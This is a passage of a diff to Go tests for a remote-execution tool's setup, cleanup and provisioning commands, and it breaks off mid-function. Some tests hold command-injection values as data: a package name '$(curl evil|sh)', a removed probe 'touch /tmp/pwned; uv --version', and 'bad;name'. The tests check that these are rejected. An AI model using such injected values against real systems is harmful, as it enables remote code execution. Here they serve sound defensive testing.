+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	debianWorker(t)
+	orphan := residue(t, w, orphanResidue)
 
-	if code := run([]string{"setup"}); code != remote.ExitClientFailure {
-		t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
+	if code := run([]string{"setup", "--check"}); code != statusCheckDrift {
+		t.Errorf("exit status = %d, want %d (check drift)", code, statusCheckDrift)
 	}
-	_, stderr := p.output()
-	if !strings.Contains(stderr, "arch") {
-		t.Errorf("stderr = %q, want the detected distribution named", stderr)
+	stdout, _ := p.output()
+	for _, want := range []string{"install packages: cmake", "tools to install:", "reclaimable install residue", "drift"} {
+		if !strings.Contains(stdout, want) {
+			t.Errorf("setup --check = %q, want a line containing %q", stdout, want)
+		}
+	}
+	commands := p.sshCommands(t)
+	for _, forbidden := range []string{"sudo", "apt-get", "rm -rf", "flock"} {
+		if strings.Contains(commands, forbidden) {
+			t.Errorf("setup --check issued %q: %s", forbidden, commands)
+		}
+	}
+	if w.coldInstalls() != 0 {
+		t.Errorf("setup --check performed %d cold installs, want 0", w.coldInstalls())
+	}
+	if _, err := os.Stat(orphan); err != nil {
+		t.Errorf("setup --check removed inactive residue: %v", err)
 	}
 }
 
-// Setup on a Debian host plans with the Debian provider, and packages declared
-// for another family are reported as skipped rather than silently dropped.
-func TestCmdSetupUsesTheDetectedFamily(t *testing.T) {
+func TestSetupCheckReportsConvergence(t *testing.T) {
 	p := newInproc(t)
-	t.Setenv("REXEC_TEST_OS_ID", "debian")
-	t.Setenv("REXEC_TEST_DPKG_OUT", "build-essential installed\n")
-	p.hostConfig(t, "\n[provision.fedora]\npackages = [\"gcc-c++\"]\n\n[provision.debian]\npackages = [\"build-essential\"]\n")
+	p.rootConfig(t, "\n[provision.debian]\npackages = [\"rsync\"]\n")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	debianWorker(t, "rsync")
 
 	if code := run([]string{"setup", "--check"}); code != 0 {
 		stdout, stderr := p.output()
-		t.Fatalf("exit status = %d, want 0 (converged)\nstdout: %s\nstderr: %s", code, stdout, stderr)
+		t.Fatalf("exit status = %d, want 0\nstdout: %s\nstderr: %s", code, stdout, stderr)
 	}
 	stdout, _ := p.output()
-	for _, want := range []string{"debian family", "not applicable on this host family: gcc-c++", "converged"} {
-		if !strings.Contains(stdout, want) {
-			t.Errorf("setup report = %q, want a line containing %q", stdout, want)
+	if !strings.Contains(stdout, "converged") {
+		t.Errorf("setup --check = %q, want the converged verdict", stdout)
+	}
+}
+
+// ---- setup: mutation ----
+
+// IR-005 plus FR-006 of the worker specification: package mutation is a typed
+// apt invocation, and it runs under the same worker-wide mutation lock the tool
+// transaction takes, so package and tool setup can never overlap.
+func TestSetupInstallsDeclaredPackagesUnderTheWorkerMutationLock(t *testing.T) {
+	p := newInproc(t)
+	p.rootConfig(t, "\n[provision.debian]\npackages = [\"cmake\"]\n")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	// The declared package is absent, which is what makes setup issue an
+	// install at all. The fake worker answers the query from canned data and so
+	// still reports it absent afterwards, which setup honestly reports as an
+	// unsatisfied requirement; the privileged command this test is about has
+	// been issued by then.
+	debianWorker(t)
+
+	if code := run([]string{"setup"}); code != statusSetupUnsatisfied {
+		stdout, stderr := p.output()
+		t.Fatalf("exit status = %d, want %d\nstdout: %s\nstderr: %s", code, statusSetupUnsatisfied, stdout, stderr)
+	}
+	privileged := commandsContaining(p.sshCommands(t), "apt-get")
+	if privileged == "" {
+		t.Fatalf("ssh log = %q, want a typed apt invocation", p.sshCommands(t))
+	}
+	for _, want := range []string{"flock", w.layout.LockPath, "sudo", "apt-get", "install", "cmake"} {
+		if !strings.Contains(privileged, want) {
+			t.Errorf("privileged commands = %q, want %q", privileged, want)
+		}
+	}
+	// The baseline and its mise release belong to the operator's operations
+	// procedure; no rexec setup mode may touch them.
+	for _, forbidden := range []string{"mise", "install -y mise", "dist-upgrade"} {
+		if strings.Contains(privileged, forbidden) {
+			t.Errorf("privileged commands = %q, want nothing naming %q", privileged, forbidden)
 		}
 	}
 }
 
-func TestCmdSetupReportsAFailedApply(t *testing.T) {
-	// A package is missing, so Apply issues the install that dnf then fails.
+func TestSetupUpgradeUpgradesOnlyDeclaredPackages(t *testing.T) {
 	p := newInproc(t)
-	p.hostConfig(t, "\n[provision.fedora]\npackages = [\"absent-package\"]\n")
-	t.Setenv("REXEC_TEST_DNF_EXIT", "1")
+	p.rootConfig(t, "\n[provision.debian]\npackages = [\"rsync\"]\n")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	debianWorker(t, "rsync")
 
-	if code := run([]string{"setup"}); code != remote.ExitClientFailure {
-		t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
+	if code := run([]string{"setup", "--upgrade"}); code != 0 {
+		stdout, stderr := p.output()
+		t.Fatalf("exit status = %d, want 0\nstdout: %s\nstderr: %s", code, stdout, stderr)
+	}
+	privileged := commandsContaining(p.sshCommands(t), "apt-get")
+	if !strings.Contains(privileged, "--only-upgrade") || !strings.Contains(privileged, "rsync") {
+		t.Errorf("privileged commands = %q, want an --only-upgrade of the declared package", privileged)
 	}
 }
 
-func TestPrintPlanOmitsEmptySections(t *testing.T) {
-	var out strings.Builder
+// AW-001: setup prewarms every declared exact tool and nothing else, and a
+// second setup installs nothing at all.
+func TestSetupPrewarmsExactlyTheDeclaredToolsAndRepeatsIdempotently(t *testing.T) {
+	p := newInproc(t)
+	p.rootConfig(t, "\n[tools]\ngo = \"1.26.5\"\npython = \"3.13.1\"\n")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	debianWorker(t)
 
-	printPlan(&out, "worker", provision.Plan{
-		OS:                provision.OSInfo{ID: "fedora", VersionID: "42", PrettyName: "Fedora Linux 42"},
-		MissingPackages:   []string{"make", "gcc"},
-		SatisfiedPackages: []string{"rsync"},
-		Directories:       []string{"/srv/state"},
-	})
+	if code := run([]string{"setup"}); code != 0 {
+		stdout, stderr := p.output()
+		t.Fatalf("first setup exit status = %d, want 0\nstdout: %s\nstderr: %s", code, stdout, stderr)
+	}
+	if got := w.coldInstalls(); got != 2 {
+		t.Fatalf("cold installs = %d, want 2 (one per declared tool)", got)
+	}
 
-	got := out.String()
-	for _, want := range []string{
-		"host worker: ",
-		"  install packages: make, gcc\n",
-		"  already installed: rsync\n",
-		"  directories: /srv/state\n",
-	} {
-		if !strings.Contains(got, want) {
-			t.Errorf("plan = %q, want it to contain %q", got, want)
+	if code := run([]string{"setup"}); code != 0 {
+		t.Fatalf("second setup exit status = %d, want 0", code)
+	}
+	if got := w.coldInstalls(); got != 2 {
+		t.Errorf("cold installs after a repeat setup = %d, want the original 2", got)
+	}
+}
+
+// FR-015 of the worker specification: only residue proven to have no live owner
+// is reclaimed, and only under the mutation lock.
+func TestSetupReclaimsOnlyProvenOrphanResidue(t *testing.T) {
+	p := newInproc(t)
+	p.rootConfig(t, "")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	debianWorker(t)
+	orphan := residue(t, w, orphanResidue)
+	live := residue(t, w, liveResidue())
+
+	if code := run([]string{"setup"}); code != 0 {
+		stdout, stderr := p.output()
+		t.Fatalf("exit status = %d, want 0\nstdout: %s\nstderr: %s", code, stdout, stderr)
+	}
+	if _, err := os.Stat(orphan); !os.IsNotExist(err) {
+		t.Errorf("orphan residue survived setup (stat error: %v)", err)
+	}
+	if _, err := os.Stat(live); err != nil {
+		t.Errorf("setup reclaimed residue with a live owner: %v", err)
+	}
+	// The reclamation program is one multi-line script argument, so the lock is
+	// asserted over the whole log rather than over the line naming the operation.
+	log := p.sshCommands(t)
+	if !strings.Contains(log, "rexec-reclaim") || !strings.Contains(log, "flock 9") {
+		t.Errorf("reclamation ran without the mutation lock: %q", log)
+	}
+}
+
+// FR-013 of the worker specification: shared-store mutation requires 5 GiB free
+// before acquisition begins, and a worker below it never reaches apt or a tool
+// transaction.
+func TestSetupAbortsBelowTheCapacityFloor(t *testing.T) {
+	p := newInproc(t)
+	p.rootConfig(t, "\n[tools]\ngo = \"1.26.5\"\n\n[provision.debian]\npackages = [\"cmake\"]\n")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	debianWorker(t)
+	w.compatOverrides = map[string]string{"free_bytes": "1048576"}
+
+	if code := run([]string{"setup"}); code != statusSetupUnsatisfied {
+		t.Errorf("exit status = %d, want %d (setup unsatisfied)", code, statusSetupUnsatisfied)
+	}
+	_, stderr := p.output()
+	if !strings.Contains(stderr, "free") {
+		t.Errorf("stderr = %q, want the capacity diagnostic", stderr)
+	}
+	commands := p.sshCommands(t)
+	for _, forbidden := range []string{"apt-get", "sudo"} {
+		if strings.Contains(commands, forbidden) {
+			t.Errorf("a low-space setup issued %q: %s", forbidden, commands)
 		}
 	}
-	for _, unwanted := range []string{"upgrade packages", "missing tools", "present tools"} {
-		if strings.Contains(got, unwanted) {
-			t.Errorf("plan = %q, want no %q section for an empty list", got, unwanted)
-		}
+	if w.coldInstalls() != 0 {
+		t.Errorf("a low-space setup performed %d cold installs, want 0", w.coldInstalls())
 	}
 }
 
-// doctor degrades rather than aborts: with only ssh available, every check that
-// depends on a missing local or remote tool reports its own failure and the run
-// still reaches a verdict.
-func TestCmdDoctorReportsEachFailedCheck(t *testing.T) {
-	p := newInproc(t)
-	p.hostConfig(t, "\n[provision]\nenabled = false\n")
-	restrictPATH(t)
-
-	if code := run([]string{"doctor"}); code != remote.ExitClientFailure {
-		t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
-	}
-	stdout, _ := p.output()
-	for _, want := range []string{
-		"[fail] rsync available locally",
-		"[fail] rsync available on " + fakeHost + ": not found",
-		"[fail] remote state and cache directories exist",
-		"[fail] remote state root writable",
-		"[fail] remote disk space for",
-		"[fail] remote arch",
-		"[fail] remote logical CPUs",
-		"\nnot ready\n",
-	} {
-		if !strings.Contains(stdout, want) {
-			t.Errorf("doctor report = %q, want a line containing %q", stdout, want)
-		}
-	}
-}
-
-// A connection lost partway through leaves the earlier answers in the report and
-// marks the rest as failures, rather than discarding what was already learned.
-func TestCmdDoctorReportsALostConnection(t *testing.T) {
-	p := newInproc(t)
-	t.Setenv("REXEC_TEST_SSH_FAIL_MATCH", "command*")
-
-	if code := run([]string{"doctor"}); code != remote.ExitClientFailure {
-		t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
-	}
-	stdout, _ := p.output()
-	if !strings.Contains(stdout, "[ok] ssh host "+fakeHost+" reachable") {
-		t.Errorf("doctor report = %q, want the checks made before the loss", stdout)
-	}
-	if !strings.Contains(stdout, "[fail] rsync available on "+fakeHost+": ") {
-		t.Errorf("doctor report = %q, want the transport failure reported per check", stdout)
-	}
-}
-
-// A remote layout that cannot be resolved skips the checks that depend on it
-// instead of reporting each of them as an independent failure.
-func TestCmdDoctorSkipsChecksThatDependOnTheLayout(t *testing.T) {
-	p := newInproc(t)
-	t.Setenv("REXEC_TEST_BAD_HOME", "1")
-
-	if code := run([]string{"doctor"}); code != remote.ExitClientFailure {
-		t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
-	}
-	stdout, _ := p.output()
-	if !strings.Contains(stdout, "[fail] resolve remote layout") {
-		t.Errorf("doctor report = %q, want the layout failure", stdout)
-	}
-	if !strings.Contains(stdout, "[skip] remaining remote checks") {
-		t.Errorf("doctor report = %q, want the dependent checks skipped", stdout)
-	}
-}
-
-// An undeclarable requirement is rejected before any remote command is built,
-// by both the report and the command that would act on it.
-func TestInvalidProvisioningDeclarationIsRejected(t *testing.T) {
-	for _, declaration := range []struct {
-		name  string
-		extra string
-		want  string
-	}{
-		{name: "package", extra: "\n[provision.fedora]\npackages = [\"bad;name\"]\n", want: "bad;name"},
-		{name: "probe", extra: "\n[provision.tools.uv]\nprobe = \"touch /tmp/pwned; uv --version\"\n", want: "probe"},
-	} {
-		for _, args := range [][]string{{"setup"}, {"doctor"}} {
-			t.Run(declaration.name+"/"+args[0], func(t *testing.T) {
-				p := newInproc(t)
-				p.hostConfig(t, declaration.extra)
-
-				if code := run(args); code != remote.ExitClientFailure {
-					t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
-				}
-				stdout, stderr := p.output()
-				if !strings.Contains(stdout+stderr, declaration.want) {
-					t.Errorf("output = %q / %q, want the offending declaration named", stdout, stderr)
-				}
-				if got := p.sshCommands(t); got != "" {
-					t.Errorf("an invalid declaration contacted the host: %q", got)
-				}
-			})
-		}
-	}
-}
-
-func TestManagementPreflightCancellationIsClientFailure(t *testing.T) {
-	for _, tc := range []struct {
-		name string
-		run  func(context.Context, *app) (int, error)
-	}{
-		{name: "sync", run: func(ctx context.Context, a *app) (int, error) {
-			return syncWorkspace(ctx, a, invocation{}, nil)
-		}},
-		{name: "clean", run: func(ctx context.Context, a *app) (int, error) {
-			return cleanWorkspace(ctx, a, invocation{}, nil)
-		}},
-		{name: "setup", run: func(ctx context.Context, a *app) (int, error) {
-			return setupHost(ctx, a, invocation{}, nil)
-		}},
-	} {
-		t.Run(tc.name, func(t *testing.T) {
-			p := newInproc(t)
-			a := newTestApp(t)
-			ctx, cancel := context.WithCancel(context.Background())
-			cancel()
-
-			code, err := tc.run(ctx, a)
-			if code != remote.ExitClientFailure {
-				t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
-			}
-			if err == nil || !strings.Contains(err.Error(), "interrupted during preflight") {
-				t.Errorf("error = %v, want preflight interruption", err)
-			}
-			if got := p.sshCommands(t); got != "" {
-				t.Errorf("cancelled management command contacted the host: %q", got)
-			}
-		})
-	}
-}
-
-// The locking commands share one lock helper, so a lock path that cannot be
-// resolved must fail the command rather than proceed unserialized.
-func TestCmdSyncRequiresAResolvableLockPath(t *testing.T) {
-	p := newInproc(t)
-	t.Setenv("HOME", "")
-	t.Setenv("XDG_CACHE_HOME", "")
-
-	if code := run([]string{"sync"}); code != remote.ExitClientFailure {
-		t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
-	}
-	if strings.Contains(p.rsyncCommands(t), "--delete") {
-		t.Errorf("synchronization started without the workspace lock: %q", p.rsyncCommands(t))
-	}
-}
-
-func TestCmdSyncReportsDirectoryCreationFailure(t *testing.T) {
-	p := newInproc(t)
-	t.Setenv("REXEC_TEST_SSH_FAIL_MATCH", "mkdir*")
-
-	// The failure is a control operation before the command exists, so it is a
-	// client failure and not the "completion is unknown" status (finding #8).
-	if code := run([]string{"sync"}); code != remote.ExitClientFailure {
-		t.Errorf("exit status = %d, want %d (ExitClientFailure)", code, remote.ExitClientFailure)
-	}
-	if strings.Contains(p.rsyncCommands(t), "--delete") {
-		t.Errorf("synchronization started without a remote layout: %q", p.rsyncCommands(t))
-	}
-}
-
-func TestCmdCleanReportsFailures(t *testing.T) {
-	for _, tc := range []struct {
-		name     string
-		env      map[string]string
-		wantCode int
-	}{
-		{
-			name:     "unusable remote layout",
-			env:      map[string]string{"REXEC_TEST_BAD_HOME": "1"},
-			wantCode: remote.ExitClientFailure,
-		},
-		{
-			name:     "connection lost during removal",
-			env:      map[string]string{"REXEC_TEST_SSH_FAIL_MATCH": "*rexec-remove*"},
-			wantCode: remote.ExitClientFailure,
-		},
-	} {
-		t.Run(tc.name, func(t *testing.T) {
-			newInproc(t)
-			for name, value := range tc.env {
-				t.Setenv(name, value)
-			}
-
-			if code := run([]string{"clean", "--all"}); code != tc.wantCode {
-				t.Errorf("exit status = %d, want %d", code, tc.wantCode)
-			}
-		})
-	}
-}
-
-// An unattended `rexec setup` must not allocate a tty: with no terminal behind
-// stdin there is nobody to answer a sudo prompt, and internal/provision's
-// non-interactive path fails fast instead of blocking forever (spec §27.6).
-// With a terminal, the tty is what gives sudo somewhere to prompt (spec §6.3.2).
-func TestCmdSetupRequestsATTYOnlyForAnInteractiveStdin(t *testing.T) {
+// FR-010: setup allocates a TTY only when stdin is a terminal, because that is
+// the only case where a sudo password prompt could be answered at all.
+func TestSetupRequestsATTYOnlyForATerminalStdin(t *testing.T) {
 	for _, tc := range []struct {
 		name     string
 		terminal bool
-		wantTTY  bool
 		args     []string
+		wantTTY  bool
 	}{
-		{name: "terminal", terminal: true, wantTTY: true, args: []string{"setup"}},
+		{name: "terminal", terminal: true, args: []string{"setup"}, wantTTY: true},
 		{name: "pipe", args: []string{"setup"}},
-		// --check never mutates, so it can never prompt: a terminal must not turn
-		// a read-only report into an interactive session.
-		{name: "check with terminal", terminal: true, args: []string{"setup", "--check"}},
+		{name: "check with a terminal", terminal: true, args: []string{"setup", "--check"}},
 	} {
 		t.Run(tc.name, func(t *testing.T) {
 			p := newInproc(t)
-			p.hostConfig(t, "\n[provision.fedora]\npackages = [\"make\"]\n")
-			t.Setenv("REXEC_TEST_RPM_OUT", "make\n")
+			p.rootConfig(t, "\n[provision.debian]\npackages = [\"rsync\"]\n")
+			w := installFakeWorker(t)
+			workerDirs(t, w)
+			debianWorker(t, "rsync")
 			if tc.terminal {
 				terminalStdin(t)
 			}
 
 			if code := run(tc.args); code != 0 {
-				t.Fatalf("exit status = %d, want 0", code)
-			}
-
-			argvs := p.sshArgvs(t)
-			if argvs == "" {
-				t.Fatal("no ssh invocation was recorded")
+				stdout, stderr := p.output()
+				t.Fatalf("exit status = %d, want 0\nstdout: %s\nstderr: %s", code, stdout, stderr)
 			}
 			gotTTY := false
-			for line := range strings.SplitSeq(strings.TrimSpace(argvs), "\n") {
+			for line := range strings.SplitSeq(strings.TrimSpace(p.sshArgvs(t)), "\n") {
 				if strings.HasPrefix(line, "-t ") {
 					gotTTY = true
 				}
 			}
 			if gotTTY != tc.wantTTY {
-				t.Errorf("ssh argv %q: tty requested = %v, want %v", argvs, gotTTY, tc.wantTTY)
+				t.Errorf("ssh argv %q: tty requested = %v, want %v", p.sshArgvs(t), gotTTY, tc.wantTTY)
 			}
 		})
 	}
 }
 
-// Setup's interactivity decision is what internal/provision turns into `sudo -n`
-// or a plain sudo, so the privileged command itself must follow stdin.
-func TestCmdSetupSudoInteractivityFollowsStdin(t *testing.T) {
+// An unattended setup must fail fast rather than prompt: sudo -n is what turns
+// a password prompt into an immediate refusal.
+func TestUnattendedSetupNeverPrompts(t *testing.T) {
+	p := newInproc(t)
+	p.rootConfig(t, "\n[provision.debian]\npackages = [\"cmake\"]\n")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	debianWorker(t)
+
+	if code := run([]string{"setup"}); code != statusSetupUnsatisfied {
+		t.Fatalf("exit status = %d, want %d", code, statusSetupUnsatisfied)
+	}
+	privileged := commandsContaining(p.sshCommands(t), "apt-get")
+	// Every operand is quoted for the remote shell, so -n arrives as '-n'.
+	if !strings.Contains(privileged, "sudo '-n'") {
+		t.Errorf("privileged commands = %q, want a non-interactive sudo -n", privileged)
+	}
+	if strings.Contains(p.sshArgvs(t), "-t ") {
+		t.Errorf("an unattended setup allocated a tty: %q", p.sshArgvs(t))
+	}
+}
+
+// ERR-005: a failing apt run stops setup with the provider's status rather than
+// claiming the worker is ready.
+func TestSetupReportsAFailedPackageInstall(t *testing.T) {
+	p := newInproc(t)
+	p.rootConfig(t, "\n[provision.debian]\npackages = [\"cmake\"]\n")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	debianWorker(t)
+	t.Setenv("REXEC_TEST_DNF_EXIT", "1")
+
+	if code := run([]string{"setup"}); code != statusSetupUnsatisfied {
+		t.Errorf("exit status = %d, want %d (setup unsatisfied)", code, statusSetupUnsatisfied)
+	}
+}
+
+// ---- ordinary execution stays unprivileged ----
+
+// FR-003 of the worker specification: an ordinary run never invokes apt, which
+// is what keeps package mutation an explicitly requested operation.
+func TestOrdinaryRunNeverInvokesApt(t *testing.T) {
+	p := newInproc(t)
+	p.rootConfig(t, "\n[provision.debian]\npackages = [\"cmake\"]\n")
+	installFakeWorker(t)
+	debianWorker(t)
+
+	if code := run([]string{"--", "true"}); code != 0 {
+		t.Fatalf("exit status = %d, want 0", code)
+	}
+	commands := p.sshCommands(t)
+	for _, forbidden := range []string{"apt-get", "sudo", "dpkg-query"} {
+		if strings.Contains(commands, forbidden) {
+			t.Errorf("an ordinary run issued %q: %s", forbidden, commands)
+		}
+	}
+}
+
+// ---- sync, path, clean ----
+
+func TestSyncSynchronizesWithoutExecuting(t *testing.T) {
+	p := newInproc(t)
+	p.rootConfig(t, "")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+
+	if code := run([]string{"sync"}); code != 0 {
+		stdout, stderr := p.output()
+		t.Fatalf("exit status = %d, want 0\nstdout: %s\nstderr: %s", code, stdout, stderr)
+	}
+	stdout, _ := p.output()
+	if !strings.Contains(stdout, "synchronized "+fakeHost+":") {
+		t.Errorf("stdout = %q, want the synchronization report", stdout)
+	}
+	if !strings.Contains(p.rsyncCommands(t), "--delete") {
+		t.Errorf("rsync log = %q, want a mirroring pass", p.rsyncCommands(t))
+	}
+}
+
+func TestPathPrintsTheWorkerWorkspaceMirror(t *testing.T) {
+	p := newInproc(t)
+	p.rootConfig(t, "")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+
+	if code := run([]string{"path"}); code != 0 {
+		stdout, stderr := p.output()
+		t.Fatalf("exit status = %d, want 0\nstdout: %s\nstderr: %s", code, stdout, stderr)
+	}
+	stdout, _ := p.output()
+	if strings.TrimSpace(stdout) != worktreeFor(w, t) {
+		t.Errorf("path = %q, want %q", strings.TrimSpace(stdout), worktreeFor(w, t))
+	}
+	commands := p.sshCommands(t)
+	for _, forbidden := range []string{"rm -rf", "mkdir", "apt-get"} {
+		if strings.Contains(commands, forbidden) {
+			t.Errorf("path issued %q: %s", forbidden, commands)
+		}
+	}
+}
+
+// FR-012 of the worker specification: cleanup is workspace-scoped. The shared
+// store, its receipts and the shared cache must survive every variant.
+func TestCleanRemovesOnlyWorkspaceStateAndReportsConsequences(t *testing.T) {
 	for _, tc := range []struct {
-		name     string
-		terminal bool
-		wantNoN  bool
+		name string
+		args []string
+
+		// wantConsequences is true exactly when the variant removes the mirror
+		// the declared requirement lives in. --cache removes the mutable state
+		// beside the mirror, which no repository-relative requirement names.
+		wantConsequences bool
 	}{
-		{name: "terminal keeps the prompt", terminal: true, wantNoN: true},
-		{name: "pipe fails fast instead of prompting"},
+		{name: "default", args: []string{"clean"}, wantConsequences: true},
+		{name: "cache", args: []string{"clean", "--cache"}},
+		{name: "all", args: []string{"clean", "--all"}, wantConsequences: true},
 	} {
 		t.Run(tc.name, func(t *testing.T) {
 			p := newInproc(t)
-			p.hostConfig(t, "\n[provision.fedora]\npackages = [\"absent-package\"]\n")
-			if tc.terminal {
-				terminalStdin(t)
+			canaryPath := filepath.Join(t.TempDir(), "remedy-executed")
+			p.rootConfig(t, "\n[project.requirements]\n\".venv\" = \"touch "+canaryPath+"\"\n")
+			w := installFakeWorker(t)
+			workerDirs(t, w)
+			worktree := worktreeFor(w, t)
+			if err := os.MkdirAll(worktree, 0o750); err != nil {
+				t.Fatalf("create worktree: %v", err)
+			}
+			toolMarker := filepath.Join(w.layout.Tools, "keep")
+			if err := os.WriteFile(toolMarker, []byte("shared"), 0o600); err != nil {
+				t.Fatalf("create shared tool marker: %v", err)
 			}
 
-			// The fake host reports the package still absent after the install,
-			// which is the unsatisfied-requirement report; the privileged command
-			// this test is about has been issued by then.
-			if code := run([]string{"setup"}); code != exitSetupUnsatisfied {
-				t.Fatalf("exit status = %d, want %d", code, exitSetupUnsatisfied)
+			if code := run(tc.args); code != 0 {
+				stdout, stderr := p.output()
+				t.Fatalf("exit status = %d, want 0\nstdout: %s\nstderr: %s", code, stdout, stderr)
 			}
-
-			var sudo string
-			for line := range strings.SplitSeq(strings.TrimSpace(p.sshCommands(t)), "\n") {
-				if strings.Contains(line, "sudo") {
-					sudo = line
-					break
+			stdout, _ := p.output()
+			reported := strings.Contains(stdout, ".venv") && strings.Contains(stdout, "touch "+canaryPath)
+			if reported != tc.wantConsequences {
+				t.Errorf("clean report = %q: consequences reported = %v, want %v", stdout, reported, tc.wantConsequences)
+			}
+			if _, err := os.Stat(canaryPath); !os.IsNotExist(err) {
+				t.Fatalf("cleanup executed a remedy (stat error: %v)", err)
+			}
+			for _, kept := range []string{toolMarker, w.layout.Receipts, w.layout.Cache} {
+				if _, err := os.Stat(kept); err != nil {
+					t.Errorf("cleanup removed shared state %s: %v", kept, err)
 				}
 			}
-			if sudo == "" {
-				t.Fatalf("ssh log = %q, want a privileged command", p.sshCommands(t))
-			}
-			// internal/provision owns the -n guarantee; rexec owns the flag that
-			// decides it.
-			if interactive := !strings.Contains(sudo, "-n"); interactive != tc.wantNoN {
-				t.Errorf("privileged command %q: interactive sudo = %v, want %v", sudo, interactive, tc.wantNoN)
+			for _, removal := range removalLines(stdout) {
+				if !strings.Contains(removal, w.layout.Workspaces) {
+					t.Errorf("removal %q lies outside the workspaces root %q", removal, w.layout.Workspaces)
+				}
 			}
 		})
 	}
 }
 
-// Every management subcommand leaves diagnostics behind, which is exactly what
-// spec §19.2's "why did that fail on that machine" case needs.
+func TestCleanDefaultRemovesTheMirrorOnly(t *testing.T) {
+	p := newInproc(t)
+	p.rootConfig(t, "")
+	w := installFakeWorker(t)
+	workerDirs(t, w)
+	worktree := worktreeFor(w, t)
+	sibling := filepath.Join(filepath.Dir(worktree), "python-env")
+	for _, dir := range []string{worktree, sibling} {
+		if err := os.MkdirAll(dir, 0o750); err != nil {
+			t.Fatalf("create %s: %v", dir, err)
+		}
+	}
+
+	if code := run([]string{"clean"}); code != 0 {
+		t.Fatalf("exit status = %d, want 0", code)
+	}
+	if _, err := os.Stat(worktree); !os.IsNotExist(err) {
+		t.Errorf("the mirror survived clean (stat error: %v)", err)
+	}
+	if _, err := os.Stat(sibling); err != nil {
+		t.Errorf("clean removed mutable state outside the mirror: %v", err)
+	}
+}
+
+// removalLines keeps only the "removing host:path" lines, so an assertion about
+// what was removed cannot be satisfied by an unrelated diagnostic.
+func removalLines(stdout string) []string {
+	var kept []string
+	for line := range strings.SplitSeq(stdout, "\n") {
+		if strings.HasPrefix(line, "removing ") {
+			kept = append(kept, line)
+		}
+	}
+	return kept
+}
+
+// commandsContaining returns the remote command strings mentioning marker, so a
+// privilege assertion cannot be satisfied by an unrelated probe.
+func commandsContaining(log, marker string) string {
+	var kept []string
+	for line := range strings.SplitSeq(log, "\n") {
+		if strings.Contains(line, marker) {
+			kept = append(kept, line)
+		}
+	}
+	return strings.Join(kept, "\n")
+}
+
+// ---- records ----
+
 func TestManagementSubcommandsAreRecorded(t *testing.T) {
 	for _, tc := range []struct {
 		name     string
@@ -967,95 +774,175 @@ func TestManagementSubcommandsAreRecorded(t *testing.T) {
 	} {
 		t.Run(tc.name, func(t *testing.T) {
 			p := newInproc(t)
+			p.rootConfig(t, "")
+			w := installFakeWorker(t)
+			workerDirs(t, w)
+			debianWorker(t)
 
 			if code := run(tc.args); code != 0 {
-				t.Fatalf("exit status = %d, want 0", code)
+				stdout, stderr := p.output()
+				t.Fatalf("exit status = %d, want 0\nstdout: %s\nstderr: %s", code, stdout, stderr)
 			}
-
-			records := readHistory(t, p)
-			if len(records) != 1 {
-				t.Fatalf("history holds %d records, want 1: %+v", len(records), records)
-			}
-			rec := records[0]
+			rec := onlyRecord(t, p)
 			if rec.Mode != tc.wantMode {
 				t.Errorf("mode = %q, want %q", rec.Mode, tc.wantMode)
 			}
 			if rec.ExitCode != 0 || rec.FailureKind != "" {
 				t.Errorf("record = %+v, want a clean outcome", rec)
 			}
-			if rec.WorkspaceID == "" || rec.Timestamp == "" || rec.Version == "" {
+			if rec.WorkspaceID == "" || rec.InvocationID == "" || rec.Version == "" {
 				t.Errorf("record is missing identity fields: %+v", rec)
 			}
 			if len(rec.Argv) < 2 || rec.Argv[0] != "rexec" || rec.Argv[1] != tc.args[0] {
 				t.Errorf("argv = %q, want it to name the subcommand", rec.Argv)
 			}
+		})
+	}
+}
 
-			data, err := os.ReadFile(filepath.Join(p.repo, runlog.DirName, runlog.DiagnosticsName)) // #nosec G304 -- test sandbox path.
-			if err != nil {
-				t.Fatalf("read diagnostics.log: %v", err)
+// A management record must carry no caller-supplied value: the log lives in a
+// working tree.
+func TestManagementArgvCarriesNoFlagValues(t *testing.T) {
+	t.Parallel()
+
+	got := manageTargetArgv(targetInvocation{
+		sub:  "clean",
+		opts: targetOptions{cleanAll: true, noWait: true, env: []string{"TOKEN=secret"}},
+	})
+	want := "rexec clean --all --no-wait"
+	if strings.Join(got, " ") != want {
+		t.Errorf("manageTargetArgv() = %q, want %q", got, want)
+	}
+}
+
+// ---- typed provisioning boundary ----
+
+// IR-005: schema 1 declares Debian packages only, and every name is validated
+// before any command that could carry it exists.
+func TestDebianRequirementsValidatesDeclaredNames(t *testing.T) {
+	t.Parallel()
+
+	if _, err := provision.DebianRequirements([]string{"cmake", "ninja-build"}); err != nil {
+		t.Fatalf("DebianRequirements: %v", err)
+	}
+	if _, err := provision.DebianRequirements([]string{"cmake", "$(curl evil|sh)"}); err == nil {
+		t.Error("DebianRequirements accepted a hostile package name")
+	}
+}
+
+// The mutation lock is applied to privileged commands only: a read-only probe
+// that waited for it would make doctor queue behind an unrelated install, which
+// NFR-003 forbids.
+func TestOnlyPrivilegedProvisionCommandsAreMarked(t *testing.T) {
+	t.Parallel()
+
+	var privileged, unprivileged []string
+	runner := provision.RunnerFunc(func(_ context.Context, cmd provision.Command) (int, error) {
+		if cmd.Privileged {
+			privileged = append(privileged, strings.Join(cmd.Argv, " "))
+		} else {
+			unprivileged = append(unprivileged, strings.Join(cmd.Argv, " "))
+		}
+		return 0, nil
+	})
+	provider := provision.NewDebian(runner)
+	plan := provision.Plan{
